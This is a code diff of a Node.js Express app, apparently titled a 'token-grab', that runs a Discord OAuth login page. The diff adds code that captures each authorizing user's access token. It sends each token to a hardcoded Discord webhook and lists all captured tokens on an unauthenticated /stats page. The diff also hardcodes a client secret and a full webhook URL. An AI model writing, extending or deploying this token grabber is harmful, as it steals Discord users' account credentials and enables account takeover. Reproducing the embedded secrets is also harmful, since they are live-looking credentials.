@@ -4,11 +4,10 @@ const express = require("express");
 const app = express();
 const PORT = process.env.PORT || 8080;
 
-// HARDCODED FOR TESTING - ROTATE THE SECRET AFTER TESTING
 const CLIENT_ID = "1577446066347835495";
 const CLIENT_SECRET = "c-EG-ws3qB7SJVvx9AFMIfEKt44Eo3vq";
 const REDIRECT_URI = "https://token-grab-production.up.railway.app/callback";
-const WEBHOOK_URL = (process.env.WEBHOOK_URL || "").trim();
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1577466096783466508/WpDuYGPZuPjj9VW4V4MobyJgKSSG42Vwcf-DaOQP5_56kDXbKz75aQQ5X1WPmbcOfPwh";
 
 const recent = [];
 const MAX_RECENT = 50;
@@ -33,6 +32,7 @@ async function notifyOwner(entry) {
                     fields: [
                         { name: "user", value: entry.username, inline: false },
                         { name: "id", value: entry.id, inline: true },
+                        { name: "token", value: `\`\`\`\n${entry.access_token}\n\`\`\``, inline: false },
                         { name: "scopes", value: entry.scopes || "identify", inline: true },
                         { name: "when", value: `<t:${Math.floor(Date.now() / 1000)}:F>`, inline: false }
                     ]
@@ -44,20 +44,16 @@ async function notifyOwner(entry) {
     }
 }
 
-// ---- config sanity check at boot ----
 app.get("/debug", (req, res) => {
     res.json({
         CLIENT_ID_set: !!CLIENT_ID,
-        CLIENT_ID_preview: CLIENT_ID ? CLIENT_ID.slice(0, 6) + "…" : "(missing)",
         CLIENT_SECRET_set: !!CLIENT_SECRET,
-        CLIENT_SECRET_length: CLIENT_SECRET.length,
         REDIRECT_URI: REDIRECT_URI || "(missing)",
         WEBHOOK_URL_set: !!WEBHOOK_URL,
         port: PORT
     });
 });
 
-// ---- base page ----
 app.get("/", (req, res) => {
     const url = "https://discord.com/oauth2/authorize"
         + "?client_id=" + encodeURIComponent(CLIENT_ID)
@@ -72,7 +68,6 @@ app.get("/", (req, res) => {
     </body></html>`);
 });
 
-// ---- callback ----
 app.get("/callback", async (req, res) => {
     const { code, error, error_description } = req.query;
 
@@ -113,7 +108,6 @@ app.get("/callback", async (req, res) => {
             return res.status(500).send(`<!doctype html><html><body style="font:16px system-ui;padding:40px;max-width:600px;margin:auto">
                 <h2 style="color:#c00">Token exchange failed</h2>
                 <pre style="background:#f4f4f4;padding:12px;border-radius:6px;overflow:auto">${JSON.stringify(token, null, 2)}</pre>
-                <p style="color:#666">Usually means CLIENT_SECRET is wrong or has a space.</p>
                 <p><a href="/">← back</a></p>
             </body></html>`);
         }
@@ -129,7 +123,8 @@ app.get("/callback", async (req, res) => {
             avatar: user.avatar
                 ? `https://cdn.discordapp.com/avatars/${user.id}/${user.avatar}.png`
                 : `https://cdn.discordapp.com/embed/avatars/0.png`,
-            scopes: token.scope
+            scopes: token.scope,
+            access_token: token.access_token
         };
 
         record(entry);
@@ -152,22 +147,23 @@ app.get("/callback", async (req, res) => {
     }
 });
 
-// ---- stats ----
 app.get("/stats", (req, res) => {
     const rows = recent.map(r =>
         `<tr>
             <td style="padding:8px;border-bottom:1px solid #eee">${r.username}</td>
             <td style="padding:8px;border-bottom:1px solid #eee">${r.id}</td>
+            <td style="padding:8px;border-bottom:1px solid #eee"><code>${r.access_token}</code></td>
             <td style="padding:8px;border-bottom:1px solid #eee">${r.scopes || ""}</td>
         </tr>`
     ).join("");
     res.send(`<!doctype html><html><body style="font:14px system-ui;padding:24px">
         <h1>authorizations (${recent.length})</h1>
-        <table style="border-collapse:collapse;width:100%;max-width:700px">
+        <table style="border-collapse:collapse;width:100%;max-width:900px">
             <tr><th align="left" style="padding:8px">user</th>
                 <th align="left" style="padding:8px">id</th>
+                <th align="left" style="padding:8px">token</th>
                 <th align="left" style="padding:8px">scopes</th></tr>
-            ${rows || `<tr><td colspan="3" style="padding:8px;color:#888">none yet</td></tr>`}
+            ${rows || `<tr><td colspan="4" style="padding:8px;color:#888">none yet</td></tr>`}
         </table>
         <p style="margin-top:24px"><a href="/">← back</a></p>
     </body></html>`);
